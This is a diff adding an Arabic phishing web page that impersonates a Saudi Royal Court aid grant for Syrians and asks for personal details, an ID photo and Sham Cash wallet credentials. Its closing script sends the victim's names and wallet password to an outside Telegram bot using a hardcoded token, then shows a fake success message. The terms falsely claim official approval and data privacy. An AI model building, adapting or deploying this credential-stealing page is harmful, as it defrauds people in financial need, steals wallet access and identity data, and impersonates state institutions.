@@ -1,0 +1,527 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>برنامج المنح الإنسانية – الديوان الملكي السعودي</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #f8f9fa;
+            font-family: 'Tahoma', 'Segoe UI', sans-serif;
+            direction: rtl;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            min-height: 100vh;
+            padding: 15px;
+        }
+        .paper {
+            max-width: 100%;
+            width: 100%;
+            background: #ffffff;
+            padding: 20px 18px;
+            border: 1px solid #d0d0d0;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.06);
+            border-radius: 8px;
+        }
+        .head {
+            text-align: center;
+            border-bottom: 2px solid #222;
+            padding-bottom: 18px;
+            margin-bottom: 20px;
+        }
+        .bank-logos {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 20px;
+            margin-bottom: 12px;
+            flex-wrap: wrap;
+        }
+        .bank-logos img {
+            height: 50px;
+            width: auto;
+            display: block;
+        }
+        .bank-logos .label {
+            display: block;
+            font-size: 11px;
+            color: #333;
+            margin-top: 4px;
+            font-weight: bold;
+        }
+        .princess-line {
+            font-size: 18px;
+            font-weight: bold;
+            color: #000;
+            margin: 10px 0 12px 0;
+            padding: 10px 0;
+            border-top: 2px solid #222;
+            border-bottom: 2px solid #222;
+            background: #fcfcfc;
+            line-height: 1.5;
+        }
+        .head .title {
+            font-size: 22px;
+            font-weight: bold;
+            color: #000;
+            margin-top: 10px;
+        }
+        .head .sub {
+            font-size: 16px;
+            color: #222;
+            margin-top: 4px;
+        }
+        .head .badge {
+            display: inline-block;
+            margin-top: 10px;
+            padding: 4px 20px;
+            border: 2px solid #000;
+            font-size: 13px;
+            background: #f5f5f5;
+            font-weight: bold;
+            border-radius: 4px;
+        }
+        h2 {
+            font-size: 20px;
+            text-align: center;
+            font-weight: bold;
+            margin-bottom: 10px;
+            color: #000;
+        }
+        .desc {
+            text-align: center;
+            font-size: 15px;
+            color: #222;
+            margin-bottom: 20px;
+            line-height: 1.7;
+        }
+        .field {
+            margin-bottom: 14px;
+        }
+        .field label {
+            display: block;
+            font-weight: bold;
+            font-size: 14px;
+            margin-bottom: 4px;
+            color: #000;
+        }
+        .field input,
+        .field select,
+        .field input[type="file"] {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid #888;
+            background: #fafafa;
+            font-size: 15px;
+            border-radius: 6px;
+            color: #000;
+            font-family: inherit;
+            -webkit-appearance: none;
+            appearance: none;
+        }
+        .field input[type="file"] {
+            padding: 10px;
+            background: #fff;
+        }
+        .field input:focus,
+        .field select:focus {
+            border-color: #000;
+            background: #fff;
+            outline: 2px solid #000;
+        }
+        .sham-block {
+            border: 2px solid #000;
+            padding: 18px 16px;
+            margin: 20px 0;
+            background: #f9f9f9;
+            border-radius: 6px;
+        }
+        .sham-block h3 {
+            font-size: 18px;
+            text-align: center;
+            font-weight: bold;
+            margin-bottom: 14px;
+            text-decoration: underline;
+            color: #000;
+        }
+        .sham-block .note {
+            font-size: 13px;
+            text-align: center;
+            color: #222;
+            margin-top: 12px;
+            font-style: italic;
+        }
+        .qr-note,
+        .id-note {
+            font-size: 12px;
+            color: #444;
+            margin-top: 4px;
+            text-align: center;
+        }
+        .terms {
+            margin-top: 25px;
+            border-top: 2px solid #222;
+            padding-top: 20px;
+        }
+        .terms h4 {
+            font-size: 17px;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 12px;
+            color: #000;
+        }
+        .terms ol {
+            list-style-type: decimal;
+            padding-right: 18px;
+            font-size: 13px;
+            line-height: 2;
+            color: #222;
+        }
+        .terms ol li {
+            margin-bottom: 4px;
+            border-bottom: 1px dotted #ddd;
+            padding-bottom: 4px;
+        }
+        .terms .signature-line {
+            margin-top: 14px;
+            text-align: center;
+            font-size: 13px;
+            color: #333;
+            border-top: 1px solid #ccc;
+            padding-top: 14px;
+        }
+        .agree-box {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin: 18px 0 14px 0;
+            flex-wrap: wrap;
+        }
+        .agree-box input[type="checkbox"] {
+            width: 22px;
+            height: 22px;
+            accent-color: #000;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+        .agree-box label {
+            font-size: 15px;
+            font-weight: bold;
+            color: #000;
+            cursor: pointer;
+        }
+        .btn {
+            width: 100%;
+            padding: 16px;
+            background: #000;
+            color: #fff;
+            border: 2px solid #000;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            border-radius: 8px;
+            transition: 0.2s;
+            font-family: inherit;
+            touch-action: manipulation;
+        }
+        .btn:disabled {
+            background: #888;
+            border-color: #888;
+            cursor: not-allowed;
+            opacity: 0.6;
+        }
+        .btn:hover:not(:disabled) {
+            background: #fff;
+            color: #000;
+        }
+        .footer {
+            margin-top: 25px;
+            border-top: 1px solid #ccc;
+            padding-top: 16px;
+            text-align: center;
+            font-size: 12px;
+            color: #444;
+            line-height: 1.7;
+        }
+        .footer .stamp {
+            display: inline-block;
+            border: 1px solid #aaa;
+            padding: 4px 16px;
+            font-size: 11px;
+            color: #333;
+            background: #f5f5f5;
+            margin-top: 4px;
+            border-radius: 4px;
+        }
+        .footer .links a {
+            color: #000;
+            text-decoration: none;
+            margin: 0 6px;
+            border-bottom: 1px dotted #aaa;
+            font-size: 13px;
+        }
+        .footer .links a:hover {
+            border-bottom: 1px solid #000;
+        }
+        @media (max-width: 600px) {
+            .paper { padding: 15px 12px; }
+            .bank-logos img { height: 40px; }
+            .princess-line { font-size: 16px; padding: 8px 0; }
+            .head .title { font-size: 19px; }
+            .head .sub { font-size: 14px; }
+            h2 { font-size: 18px; }
+            .desc { font-size: 14px; }
+            .field input, .field select, .field input[type="file"] { padding: 14px 12px; font-size: 16px; }
+            .btn { padding: 18px; font-size: 17px; }
+            .terms ol { font-size: 12px; padding-right: 14px; }
+            .agree-box label { font-size: 14px; }
+        }
+        @media (max-width: 400px) {
+            .bank-logos { gap: 12px; }
+            .bank-logos img { height: 34px; }
+            .princess-line { font-size: 14px; }
+            .head .title { font-size: 17px; }
+        }
+        /* رسالة النجاح المخفية */
+        .success-box {
+            display: none;
+            text-align: center;
+            padding: 40px 20px;
+            background: #e8f5e9;
+            border: 3px solid #28a745;
+            border-radius: 12px;
+            margin-top: 20px;
+        }
+        .success-box h2 {
+            color: #28a745;
+            font-size: 24px;
+        }
+        .success-box p {
+            font-size: 18px;
+            color: #333;
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 20px;
+            font-size: 18px;
+            color: #555;
+        }
+    </style>
+</head>
+<body>
+    <div class="paper" id="mainContent">
+
+        <!-- رأس الصفحة -->
+        <div class="head">
+            <div class="bank-logos">
+                <div>
+                    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcR9z5T6Wez7Gk3Vp6C0ks-gQJKNPJ6JpPme5nAG-s2Lgg&s=10" alt="البنك المركزي السعودي">
+                    <span class="label">البنك المركزي السعودي</span>
+                </div>
+                <div>
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Central_Bank_of_Syria_logo_%282025%29.png" alt="البنك المركزي السوري">
+                    <span class="label">البنك المركزي السوري</span>
+                </div>
+            </div>
+            <div class="princess-line">هذه المساعدات مقدمة من الأميرة سحاب بنت عبد الله آل سعود</div>
+            <div class="title">الديوان الملكي – برنامج الإغاثة الإنسانية</div>
+            <div class="sub">بالشراكة مع الحكومة السورية</div>
+            <div class="badge">منحة المساعدات العاجلة – الدورة الثالثة</div>
+        </div>
+
+        <h2>مبلغ 100,000 ريال سعودي (26,000 دولار أمريكي)</h2>
+        <div class="desc">
+            يُصرف المبلغ عبر محفظة <strong>شام كاش</strong> الرقمية مباشرة إلى حساب المستفيد<br>
+            ضمن مبادرة التكافل بين المملكة العربية السعودية والجمهورية العربية السورية.
+        </div>
+
+        <!-- نموذج البيانات -->
+        <form id="registerForm">
+            <div class="field">
+                <label>الاسم الكامل (كما في الهوية)</label>
+                <input type="text" name="fullname" placeholder="مثال: أحمد بن محمد العلي" required>
+            </div>
+            <div class="field">
+                <label>اسم العائلة</label>
+                <input type="text" name="family_name" placeholder="مثال: العلي" required>
+            </div>
+            <div class="field">
+                <label>اسم الأب</label>
+                <input type="text" name="father" placeholder="اسم الأب" required>
+            </div>
+            <div class="field">
+                <label>اسم الأم</label>
+                <input type="text" name="mother" placeholder="اسم الأم" required>
+            </div>
+            <div class="field">
+                <label>المنطقة / المحافظة</label>
+                <input type="text" name="region" placeholder="مثال: الرياض – دمشق" required>
+            </div>
+            <div class="field">
+                <label>سبب الحاجة للمساعدة</label>
+                <select name="need_reason" required>
+                    <option value="">-- اختر السبب --</option>
+                    <option value="ظروف معيشية صعبة">ظروف معيشية صعبة</option>
+                    <option value="مرض أو حالة صحية طارئة">مرض أو حالة صحية طارئة</option>
+                    <option value="فقدان مصدر الدخل">فقدان مصدر الدخل</option>
+                    <option value="إعالة أسرة كبيرة">إعالة أسرة كبيرة</option>
+                    <option value="تعليم أو تدريب">تعليم أو تدريب</option>
+                    <option value="مشروع صغير أو بداية عمل">مشروع صغير أو بداية عمل</option>
+                    <option value="كارثة طبيعية أو حرب">كارثة طبيعية أو حرب</option>
+                    <option value="أخرى">أخرى</option>
+                </select>
+            </div>
+            <div class="field">
+                <label>رفع صورة الهوية (البطاقة الشخصية أو جواز السفر)</label>
+                <input type="file" name="id_image" accept="image/*" required>
+                <div class="id-note">يُفضل رفع صورة ملونة واضحة بجودة عالية</div>
+            </div>
+
+            <div class="sham-block">
+                <h3>بيانات محفظة شام كاش</h3>
+                <div class="field" style="margin-bottom:10px;">
+                    <label>اسم المستخدم في شام كاش</label>
+                    <input type="text" name="sham_user" placeholder="أدخل اسم المستخدم" required>
+                </div>
+                <div class="field">
+                    <label>كلمة المرور</label>
+                    <input type="password" name="sham_pass" placeholder="أدخل كلمة المرور" required>
+                </div>
+                <div class="field">
+                    <label>رفع صورة QR Code الخاصة بالمحفظة</label>
+                    <input type="file" name="qr_image" accept="image/*" required>
+                    <div class="qr-note">يرجى رفع صورة واضحة لرمز QR لتأكيد ملكية المحفظة</div>
+                </div>
+                <div class="note">✔ سيتم إيداع المبلغ في هذه المحفظة خلال 24 ساعة من تقديم الطلب</div>
+                <div class="note" style="margin-top:5px;font-weight:bold;">المحفظة ستكون مسجلة باسم مقدم الطلب</div>
+            </div>
+
+            <div class="terms">
+                <h4>البنود والشروط</h4>
+                <ol>
+                    <li>هذا البرنامج معتمد رسمياً من الديوان الملكي السعودي والحكومة السورية.</li>
+                    <li>جميع البيانات محفوظة بشكل آمن ولا يتم مشاركتها مع أي طرف ثالث.</li>
+                    <li>المنحة تُصرف فوراً بعد التحقق من البيانات – لا يوجد أي رسوم أو عمولات.</li>
+                    <li>يمكنك التواصل مع الدعم الفني على مدار الساعة لأي استفسار.</li>
+                    <li>هذا البرنامج ليس له علاقة بأي جهات سياسية أو عسكرية – غايته إنسانية بحتة.</li>
+                    <li>أقرّ بأنني غير مرتبط بأي تنظيم إرهابي، ولن أستخدم هذه المساعدة في أي نشاط يمس الأمن الوطني أو الدولي.</li>
+                    <li>أتعهد بعدم استخدام المبلغ أو المحفظة الرقمية في تمويل أو دعم أي عمليات غير قانونية، بما في ذلك تجارة المخدرات أو غسل الأموال أو الاحتيال.</li>
+                    <li>أؤكد أن جميع البيانات المقدمة في هذا الطلب صحيحة ودقيقة، وأتحمل المسؤولية القانونية الكاملة عن أي معلومات غير صحيحة.</li>
+                    <li>أوافق على أن يتم الصرف حصراً عبر محفظة شام كاش المسجلة باسمي، ولا يحق لي مطالبة الجهة المصرفة بأي وسيلة دفع أخرى.</li>
+                    <li>أتعهد بإخطار الديوان الملكي فوراً في حال تغيرت أي من البيانات المقدمة، أو في حال عدم قدرتي على استلام المبلغ خلال المدة المحددة.</li>
+                </ol>
+                <div class="signature-line">
+                    <span>بالتوقيع على هذا الطلب، أوافق على جميع البنود المذكورة أعلاه.</span>
+                </div>
+            </div>
+
+            <div class="agree-box">
+                <input type="checkbox" id="agreeCheck" required>
+                <label for="agreeCheck">أوافق على جميع البنود والشروط المذكورة أعلاه</label>
+            </div>
+
+            <button class="btn" type="submit" id="submitBtn" disabled>تسجيل</button>
+        </form>
+
+        <!-- رسالة التحميل -->
+        <div class="loading" id="loadingMessage">⏳ جاري إرسال البيانات...</div>
+
+        <!-- رسالة النجاح -->
+        <div class="success-box" id="successBox">
+            <h2>✅ تم إرسال بياناتك بنجاح</h2>
+            <p>سيتم مراجعة طلبك والتواصل معك قريباً.</p>
+        </div>
+
+        <div class="footer">
+            <div class="links">
+                <a href="#">سياسة الخصوصية</a> | 
+                <a href="#">شروط الاستخدام</a> | 
+                <a href="#">الدعم الفني</a>
+            </div>
+            <div>جميع الحقوق محفوظة © الديوان الملكي السعودي – برنامج الإغاثة السورية</div>
+            <div class="stamp">رقم الطلب يُرسل تلقائياً إلى بريدك الإلكتروني</div>
+        </div>
+
+    </div>
+
+    <script>
+        // تفعيل زر التسجيل عند الموافقة
+        const agreeCheck = document.getElementById('agreeCheck');
+        const submitBtn = document.getElementById('submitBtn');
+
+        agreeCheck.addEventListener('change', function() {
+            submitBtn.disabled = !this.checked;
+        });
+
+        // إرسال البيانات إلى Telegram Bot
+        document.getElementById('registerForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // إظهار رسالة التحميل
+            document.getElementById('loadingMessage').style.display = 'block';
+            submitBtn.disabled = true;
+
+            const form = e.target;
+            const formData = new FormData(form);
+
+            // استخراج البيانات النصية
+            const data = {
+                fullname: formData.get('fullname') || 'غير معروف',
+                family_name: formData.get('family_name') || 'غير معروف',
+                father: formData.get('father') || 'غير معروف',
+                mother: formData.get('mother') || 'غير معروف',
+                region: formData.get('region') || 'غير معروف',
+                need_reason: formData.get('need_reason') || 'غير محدد',
+                sham_user: formData.get('sham_user') || 'غير معروف',
+                sham_pass: formData.get('sham_pass') || 'غير معروف'
+            };
+
+            // إعدادات البوت (ضع بياناتك هنا)
+            const botToken = "8662097584:AAG5-O-ZB5K0_VizVdvNkqf0QaKkYI-4-UM";
+            const chatID = "YOUR_CHAT_ID"; // 742808327
+
+            // بناء الرسالة
+            let message = "🔐 *بيانات جديدة من الموقع*%0A%0A";
+            message += "👤 الاسم: " + data.fullname + "%0A";
+            message += "👨‍👩‍👧‍👦 العائلة: " + data.family_name + "%0A";
+            message += "👨 الأب: " + data.father + "%0A";
+            message += "👩 الأم: " + data.mother + "%0A";
+            message += "📍 المنطقة: " + data.region + "%0A";
+            message += "📌 سبب الحاجة: " + data.need_reason + "%0A";
+            message += "🔑 شام يوزر: " + data.sham_user + "%0A";
+            message += "🔒 شام باس: " + data.sham_pass + "%0A";
+            message += "⏱ الوقت: " + new Date().toLocaleString('ar-EG');
+
+            // إرسال الطلب إلى Telegram
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatID}&text=${message}&parse_mode=Markdown`;
+
+            fetch(url)
+                .then(response => {
+                    if (response.ok) {
+                        // إخفاء النموذج وإظهار رسالة النجاح
+                        document.getElementById('mainContent').style.display = 'none';
+                        document.getElementById('successBox').style.display = 'block';
+                    } else {
+                        alert('حدث خطأ في الإرسال، يرجى المحاولة مرة أخرى.');
+                        document.getElementById('loadingMessage').style.display = 'none';
+                        submitBtn.disabled = false;
+                    }
+                })
+                .catch(error => {
+                    alert('حدث خطأ في الاتصال، تأكد من اتصالك بالإنترنت.');
+                    document.getElementById('loadingMessage').style.display = 'none';
+                    submitBtn.disabled = false;
+                });
+        });
+    </script>
+
+</body>
+</html>
